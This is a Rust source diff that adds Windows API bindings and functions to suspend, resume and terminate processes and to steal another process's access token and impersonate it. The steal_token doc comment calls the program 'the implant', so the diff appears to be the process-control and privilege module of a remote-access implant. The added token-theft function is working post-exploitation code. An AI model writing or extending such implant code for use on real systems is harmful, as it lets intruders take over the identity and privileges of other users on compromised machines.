@@ -273,8 +273,38 @@ mod sys {
         pub fn TerminateProcess(handle: HANDLE, code: UINT) -> BOOL;
     }
 
+    #[link(name = "ntdll")]
+    extern "system" {
+        pub fn NtSuspendProcess(process: HANDLE) -> LONG;
+        pub fn NtResumeProcess(process: HANDLE) -> LONG;
+    }
+
+    #[link(name = "advapi32")]
+    extern "system" {
+        pub fn OpenProcessToken(
+            process: HANDLE,
+            access: DWORD,
+            token: *mut HANDLE,
+        ) -> BOOL;
+        pub fn DuplicateTokenEx(
+            token: HANDLE,
+            access: DWORD,
+            attributes: *mut c_void,
+            impersonation: DWORD,
+            token_type: DWORD,
+            new_token: *mut HANDLE,
+        ) -> BOOL;
+        pub fn ImpersonateLoggedOnUser(token: HANDLE) -> BOOL;
+    }
+
     pub const TH32CS_SNAPPROCESS: DWORD = 0x0000_0002;
     pub const PROCESS_TERMINATE: DWORD = 0x0000_0001;
+    pub const PROCESS_SUSPEND_RESUME: DWORD = 0x0000_0800;
+    pub const PROCESS_QUERY_INFORMATION: DWORD = 0x0000_0400;
+    pub const TOKEN_ALL_ACCESS: DWORD = 0x000F_01FF;
+    pub const TOKEN_IMPERSONATE: DWORD = 0x0000_0004;
+    pub const SECURITY_IMPERSONATION: DWORD = 2;
+    pub const TOKEN_TYPE_TOKEN_IMPERSONATION: DWORD = 1;
     pub const INVALID_HANDLE_VALUE: HANDLE = -1isize as HANDLE;
 }
 
@@ -334,6 +364,82 @@ fn terminate(pid: u32) -> Result<bool, String> {
         let done = sys::TerminateProcess(handle, 1) != 0;
         sys::CloseHandle(handle);
         Ok(done)
+    }
+}
+
+/// Suspend a process: every thread of it is frozen, so it makes no
+/// progress until the operator resumes it.
+#[cfg(windows)]
+pub fn suspend(pid: u32) -> Result<String, String> {
+    unsafe {
+        let handle = sys::OpenProcess(sys::PROCESS_SUSPEND_RESUME, 0, pid);
+        if handle.is_null() {
+            return Err(format!("cannot open process {pid}: access denied"));
+        }
+        let done = sys::NtSuspendProcess(handle) == 0;
+        sys::CloseHandle(handle);
+        if done {
+            Ok(format!("process {pid} suspended"))
+        } else {
+            Err(format!("could not suspend process {pid}"))
+        }
+    }
+}
+
+/// Resume a process that was suspended.
+#[cfg(windows)]
+pub fn resume(pid: u32) -> Result<String, String> {
+    unsafe {
+        let handle = sys::OpenProcess(sys::PROCESS_SUSPEND_RESUME, 0, pid);
+        if handle.is_null() {
+            return Err(format!("cannot open process {pid}: access denied"));
+        }
+        let done = sys::NtResumeProcess(handle) == 0;
+        sys::CloseHandle(handle);
+        if done {
+            Ok(format!("process {pid} resumed"))
+        } else {
+            Err(format!("could not resume process {pid}"))
+        }
+    }
+}
+
+/// Steal the token of another process and impersonate it.
+///
+/// The implant opens the target process, duplicates its primary token and
+/// impersonates it, so every later call runs under the target's identity.
+#[cfg(windows)]
+pub fn steal_token(pid: u32) -> Result<String, String> {
+    unsafe {
+        let handle = sys::OpenProcess(sys::PROCESS_QUERY_INFORMATION, 0, pid);
+        if handle.is_null() {
+            return Err(format!("cannot open process {pid}: access denied"));
+        }
+        let mut token: sys::HANDLE = std::ptr::null_mut();
+        let ok = sys::OpenProcessToken(handle, sys::TOKEN_ALL_ACCESS, &mut token);
+        sys::CloseHandle(handle);
+        if ok == 0 {
+            return Err(format!("cannot open token of process {pid}"));
+        }
+        let mut dup: sys::HANDLE = std::ptr::null_mut();
+        let ok = sys::DuplicateTokenEx(
+            token,
+            sys::TOKEN_ALL_ACCESS,
+            std::ptr::null_mut(),
+            sys::SECURITY_IMPERSONATION,
+            sys::TOKEN_TYPE_TOKEN_IMPERSONATION,
+            &mut dup,
+        );
+        sys::CloseHandle(token);
+        if ok == 0 {
+            return Err(format!("cannot duplicate token of process {pid}"));
+        }
+        let ok = sys::ImpersonateLoggedOnUser(dup);
+        sys::CloseHandle(dup);
+        if ok == 0 {
+            return Err(format!("cannot impersonate token of process {pid}"));
+        }
+        Ok(format!("impersonating token of process {pid}"))
     }
 }
 
